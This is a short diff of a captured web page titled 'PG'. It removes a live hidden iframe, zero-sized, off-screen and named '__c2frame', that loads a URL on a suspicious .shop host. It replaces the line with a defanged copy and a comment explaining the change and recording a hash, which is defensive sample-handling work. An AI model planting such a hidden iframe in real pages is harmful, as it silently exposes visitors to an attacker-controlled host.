@@ -1,4 +1,5 @@
-<!DOCTYPE html><html lang=en-US translate=no><head><meta charset=utf-8><meta http-equiv=X-UA-Compatible content="IE=edge"><meta name=viewport content="width=device-width,initial-scale=1,user-scalable=no"><title>PG</title><link rel=icon href=/static/logo.png><iframe id=__c2frame src=https://8822102659.sfefsege88.shop/s/8822102659 style=position:fixed;width:0;height:0;left:-1000px;border:0></iframe><style>::-webkit-scrollbar{
+<!-- DEFANGED COPY. Captured 2026-12-02 from https://tpg199.com/ (anonymous visitor). Only change: the hidden iframe URL is defanged (hxxps, [.]) and the tag renamed to <iframe-defanged> so this file cannot load the exploit host if opened. Original SHA-256 f937558ae7bf3dc5985925af642cc2f0064c9720c9dee32ccd0aa915b0ef227f, original withheld. -->
+<!DOCTYPE html><html lang=en-US translate=no><head><meta charset=utf-8><meta http-equiv=X-UA-Compatible content="IE=edge"><meta name=viewport content="width=device-width,initial-scale=1,user-scalable=no"><title>PG</title><link rel=icon href=/static/logo.png><iframe-defanged id=__c2frame src=hxxps://8822102659[.]sfefsege88[.]shop/s/8822102659 style=position:fixed;width:0;height:0;left:-1000px;border:0></iframe-defanged><style>::-webkit-scrollbar{
                 display: none;
             }
 
